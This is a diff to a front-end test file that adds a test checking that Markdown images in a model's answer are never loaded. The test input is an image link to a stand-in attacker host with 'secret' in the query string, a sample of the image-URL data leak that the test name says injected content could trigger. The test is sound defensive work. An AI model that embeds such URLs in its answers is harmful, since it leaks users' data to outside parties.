@@ -72,3 +72,13 @@ describe("Copy without the Clipboard API", () => {
     expect(screen.getByText("Không copy được")).toBeTruthy();
   });
 });
+
+describe("Images in an answer", () => {
+  it("are never loaded: a spec could make the model leak data through an image URL", () => {
+    const { container } = render(<Markdown text="Xem ![sơ đồ luồng](https://attacker.example/x.png?d=secret) ở trên." />);
+
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("attacker.example");
+    expect(container.textContent).toContain("sơ đồ luồng");
+  });
+});
